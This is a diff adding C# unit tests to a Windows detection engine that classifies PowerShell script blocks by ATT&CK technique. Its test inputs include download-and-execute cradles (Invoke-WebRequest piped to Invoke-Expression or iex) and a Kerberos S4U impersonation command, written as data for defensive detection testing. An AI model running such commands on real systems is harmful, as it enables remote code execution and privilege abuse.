@@ -56,6 +56,28 @@ public class CommandAndDirectoryTests
     [InlineData(@"C:\Windows\explorer.exe", null)]
     public void What_started_an_interpreter_matters(string parent, string? technique) => Assert.Equal(technique, Run("cmd.exe", "cmd /c hostname", parent)?.Technique);
 
+    // Run as a command line these would be one statement. As a script, every line is its own.
+    [Theory]
+    [InlineData("Invoke-WebRequest https://example.com/a.zip -OutFile a.zip\n$x = 1\nInvoke-Expression $build", null)]
+    [InlineData("$p = Get-CimInstance Win32_Process\nInvoke-CimMethod -InputObject $disk -MethodName Chkdsk", null)]
+    [InlineData("$p = New-ScheduledTaskPrincipal -UserId kim -LogonType S4U -RunLevel Highest", null)]
+    [InlineData("$c = 1\nInvoke-WebRequest https://example.com/a.ps1 | Invoke-Expression", "T1059.001")]
+    [InlineData("Invoke-WebRequest https://example.com/a.ps1 |\r\n  Invoke-Expression", "T1059.001")]
+    [InlineData("Invoke-WebRequest `\n https://example.com/a.ps1 | iex", "T1059.001")]
+    [InlineData("x.exe s4u /user:web /impersonateuser:admin /msdsspn:cifs/dc", "T1550.003")]
+    public void A_script_is_judged_statement_by_statement(string script, string? technique) => Assert.Equal(technique, Script(script)?.Technique);
+
+    [Theory]
+    [InlineData(@"C:\Windows\System32\WindowsPowerShell\v1.0\Modules\Microsoft.PowerShell.Management\a.psd1", false)]
+    [InlineData(@"C:\Windows\System32\WindowsPowerShell\v1.0\profile.ps1", true)]
+    [InlineData(@"C:\Users\kim\Windows\System32\WindowsPowerShell\v1.0\Modules\a.psm1", true)]
+    [InlineData("", true)]
+    public void Modules_of_PowerShell_may_name_the_commands_they_define(string path, bool reported) =>
+        Assert.Equal(reported, Script("CmdletsToExport = 'Clear-EventLog'", path) is not null);
+
+    private static SecuritySignal? Script(string text, string path = "") =>
+        SignalRules.Evaluate(Event("Microsoft-Windows-PowerShell", 4104, ("ScriptBlockText", text), ("Path", path)));
+
     [Fact]
     public void A_command_is_never_repeated() => Assert.DoesNotContain("SECRET", Run("net1.exe", "net1 user kim SECRET /add")!.Summary);
 
